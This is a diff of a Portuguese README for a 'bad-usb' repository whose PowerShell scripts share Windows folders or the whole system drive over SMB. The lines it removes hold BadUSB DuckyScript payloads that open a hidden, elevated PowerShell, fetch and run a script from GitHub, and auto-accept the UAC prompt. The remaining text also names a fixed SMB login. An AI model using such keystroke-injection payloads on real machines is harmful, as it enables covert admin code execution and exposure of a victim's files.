@@ -20,7 +20,6 @@
 - [Requisitos](#requisitos)
 - [Instalação rápida](#instalação-rápida)
 - [Executar pelo Win+R (como Administrador)](#executar-pelo-winr-como-administrador)
-- [DuckyScripts (Bruce / Cardputer ADV)](#duckyscripts-bruce--cardputer-adv)
 - [Como funciona](#como-funciona)
 - [Parâmetros](#parâmetros)
 - [Acessar do celular](#acessar-do-celular)
@@ -32,16 +31,12 @@
 
 ## O que tem aqui
 
-| Pasta | Script PowerShell | DuckyScripts e launcher | O que compartilha | Share |
-|---|---|---|---|---|
-| [`SMB/Documentos/`](SMB/Documentos/) | `Compartilhar-Documentos.ps1` | `duckyscript-remoto.txt`, `duckyscript-launcher.txt`, `smb-doc.cmd` | A pasta **Documentos** do perfil (inclui OneDrive redirecionado) | `Documentos` |
-| [`SMB/DiscoLocal/`](SMB/DiscoLocal/) | `Compartilhar-DiscoLocal.ps1` | `duckyscript-remoto.txt`, `duckyscript-launcher.txt`, `smb-disco.cmd` | A **raiz do disco do sistema** (`$env:SystemDrive\`, normalmente `C:\`) | `DiscoLocal` |
+| Pasta | Script PowerShell | O que compartilha | Share |
+|---|---|---|---|
+| [`SMB/Documentos/`](SMB/Documentos/) | `Compartilhar-Documentos.ps1` | A pasta **Documentos** do perfil (inclui OneDrive redirecionado) | `Documentos` |
+| [`SMB/DiscoLocal/`](SMB/DiscoLocal/) | `Compartilhar-DiscoLocal.ps1` | A **raiz do disco do sistema** (`$env:SystemDrive\`, normalmente `C:\`) | `DiscoLocal` |
 
-Tudo o que é script fica dentro da pasta [`SMB/`](SMB/); apenas o `README.md` permanece na raiz para aparecer na página inicial do GitHub. Cada subpasta contém o `.ps1` correspondente e os DuckyScripts prontos para o Bruce (BadUSB) no Cardputer ADV:
-
-- **`duckyscript-remoto.txt`** — baixa e executa o `.ps1` direto do GitHub (digita símbolos; exige layout do Bruce igual ao do Windows).
-- **`duckyscript-launcher.txt`** — digita apenas o nome de um `.cmd` no PATH (funciona com Bruce em English no Windows pt-BR ABNT2).
-- **`smb-doc.cmd` / `smb-disco.cmd`** — launchers que chamam o `.ps1` da mesma pasta via `%~dp0`; o próprio `.ps1` pede elevação.
+Tudo o que é script fica dentro da pasta [`SMB/`](SMB/); apenas o `README.md` permanece na raiz para aparecer na página inicial do GitHub.
 
 Os dois scripts PowerShell:
 
@@ -133,73 +128,6 @@ Set-Location C:\SMB
 
 > [!IMPORTANT]
 > Se o UAC pedir as credenciais de **outro** administrador, o script de Documentos usará o perfil desse outro admin. Nesse caso, informe o usuário desejado com `-TargetUser usuario` (ou use o de disco com `-GrantUserProfiles`).
-
-## DuckyScripts (Bruce / Cardputer ADV)
-
-Cada subpasta de `SMB/` traz dois DuckyScripts em `.txt` (formato aceito pelo BadUSB do Bruce) mais o launcher `.cmd` correspondente:
-
-| Pasta | Remoto (baixa do GitHub) | Launcher (sem símbolos) | Launcher `.cmd` |
-|---|---|---|---|
-| `SMB/Documentos/` | [`duckyscript-remoto.txt`](SMB/Documentos/duckyscript-remoto.txt) | [`duckyscript-launcher.txt`](SMB/Documentos/duckyscript-launcher.txt) | `smb-doc.cmd` |
-| `SMB/DiscoLocal/` | [`duckyscript-remoto.txt`](SMB/DiscoLocal/duckyscript-remoto.txt) | [`duckyscript-launcher.txt`](SMB/DiscoLocal/duckyscript-launcher.txt) | `smb-disco.cmd` |
-
-### Regra de teclado (importante)
-
-O teclado HID envia **posições de tecla**; o layout configurado no Bruce precisa ser igual ao layout ativo do Windows no momento em que o texto é digitado:
-
-| Bruce (Config → BadUSB/BLE → Keyboard Layout) | Windows ativo | Resultado |
-|---|---|---|
-| `Portuguese (Brazil)` | pt-BR ABNT2 | Símbolos e comandos completos funcionam |
-| `English (US)` | English (US) | Símbolos e comandos completos funcionam |
-| `English (US)` | pt-BR ABNT2 | Só o DuckyScript de **launcher** (letras, hífen e ponto) funciona |
-| `Portuguese (Brazil)` | English (US) | Símbolos saem errados |
-
-- Se o seu firmware Bruce só oferece **English** no Cardputer ADV, use o `duckyscript-launcher.txt` (ele digita apenas `smb-doc.cmd` ou `smb-disco.cmd`) **ou** adicione o layout English (US) no Windows e alterne com `Win+Space` antes de rodar o `duckyscript-remoto.txt`.
-- O **UAC** depende do idioma da interface do Windows: em pt-BR o botão é **Sim** (`ALT s`); em inglês é **Yes** (`ALT y`).
-- Os DuckyScripts remotos usam `-NoExit` e URLs curtas de `github.com/.../raw/main/...`; os comandos têm **247** e **228** caracteres (abaixo do limite de ~259 do Win+R).
-
-### Variante launcher (recomendada para Bruce em English + Windows pt-BR)
-
-O launcher `.cmd` e o `.ps1` precisam ficar **na mesma pasta**, e o `.cmd` precisa estar acessível pelo PATH. Duas formas:
-
-1. Copie o `.cmd` e o `.ps1` da pasta para `%LOCALAPPDATA%\Microsoft\WindowsApps` (que já está no PATH), ou
-2. Coloque os dois arquivos numa pasta (ex.: `C:\SMB\DiscoLocal`) e adicione essa pasta ao PATH do usuário. O `.cmd` usa `%~dp0`, então encontra o `.ps1` ao lado.
-
-Conteúdo do DuckyScript de launcher do disco:
-
-```
-DELAY 1000
-GUI r
-DELAY 600
-STRING smb-disco.cmd
-ENTER
-DELAY 2500
-ALT s
-```
-
-Para Documentos, use `STRING smb-doc.cmd`. O launcher chama o `.ps1` (com `-GrantUserProfiles` no caso do disco) e o próprio script pede a elevação via UAC.
-
-### Variante remota (baixa o `.ps1` do GitHub)
-
-Use quando o layout do Bruce estiver alinhado ao Windows (por exemplo, `Portuguese (Brazil)` no Bruce atualizado + Windows pt-BR, ou `English (US)` nos dois). Exemplo do disco:
-
-```
-DELAY 1000
-GUI r
-DELAY 600
-STRING powershell -w hidden -Command "Start-Process powershell -Verb RunAs -ArgumentList '-NoExit -NoP -ep Bypass & ([scriptblock]::Create((irm https://github.com/gui-bsx/bad-usb/raw/main/SMB/DiscoLocal/Compartilhar-DiscoLocal.ps1))) -GrantUserProfiles'"
-ENTER
-DELAY 2500
-ALT s
-```
-
-URLs usadas (redirecionam para o raw do branch `main`):
-
-- `https://github.com/gui-bsx/bad-usb/raw/main/SMB/DiscoLocal/Compartilhar-DiscoLocal.ps1`
-- `https://github.com/gui-bsx/bad-usb/raw/main/SMB/Documentos/Compartilhar-Documentos.ps1`
-
-> [!WARNING]
-> `irm ... | iex`/scriptblock executado como administrador é execução remota de código. Como o repositório é público, qualquer alteração futura em `main` será executada elevada em quem rodar o DuckyScript remoto. Use somente em máquinas suas/autorizadas; para fixar uma versão, troque `main` pelo hash do commit na URL.
 
 ## Como funciona
 
@@ -333,7 +261,6 @@ icacls "$env:USERPROFILE\Documents" /remove:g "COMPUTADOR\smbuser"
 |---|---|---|
 | `Não é possível localizar um parâmetro posicional que aceite o argumento 'True'` | Versão antiga do script com `-AccountNeverExpires $true` | Atualize para a versão atual deste repositório |
 | Janela elevada fica azul/vazia por vários minutos | `-GrantUserProfiles` propagando ACL herdada no perfil inteiro (milhares de arquivos) | Aguarde o término; não feche no meio. Se não precisar do perfil inteiro, use o share `Documentos` ou rode o script de disco sem `-GrantUserProfiles` |
-| DuckyScript digita `^`, `~`, `;` no lugar de `"`, `'`, `:` | Layout do Bruce diferente do layout ativo do Windows | Use `Portuguese (Brazil)` no Bruce + Windows ABNT2, ou `English (US)` nos dois; no Bruce só English, use o `duckyscript-launcher.txt` |
 | Celular não encontra o PC | Redes diferentes, rede de convidados com isolamento ou firewall de terceiros | Use o mesmo Wi-Fi/LAN; desative isolamento de clientes; libere TCP 445 no firewall de terceiros |
 | Aviso de que a rede está como Pública | Perfil de rede `Public` | Em rede confiável: `Set-NetConnectionProfile -InterfaceAlias 'Wi-Fi' -NetworkCategory Private` |
 | Acesso negado ao conectar | Usuário/senha incorretos ou falta NTFS | Use `COMPUTADOR\smbuser` e `3545`; para disco, use `-GrantUserProfiles` |
@@ -371,15 +298,9 @@ bad-usb/
 ├── README.md
 └── SMB/
     ├── DiscoLocal/
-    │   ├── Compartilhar-DiscoLocal.ps1   # compartilha a raiz do disco do sistema
-    │   ├── duckyscript-remoto.txt        # Bruce/Cardputer ADV: baixa o .ps1 do GitHub
-    │   ├── duckyscript-launcher.txt      # Bruce/Cardputer ADV: digita so "smb-disco.cmd"
-    │   └── smb-disco.cmd                 # launcher que chama o .ps1 da mesma pasta
+    │   └── Compartilhar-DiscoLocal.ps1   # compartilha a raiz do disco do sistema
     └── Documentos/
-        ├── Compartilhar-Documentos.ps1   # compartilha a pasta Documentos
-        ├── duckyscript-remoto.txt        # Bruce/Cardputer ADV: baixa o .ps1 do GitHub
-        ├── duckyscript-launcher.txt      # Bruce/Cardputer ADV: digita so "smb-doc.cmd"
-        └── smb-doc.cmd                   # launcher que chama o .ps1 da mesma pasta
+        └── Compartilhar-Documentos.ps1   # compartilha a pasta Documentos
 ```
 
 ---
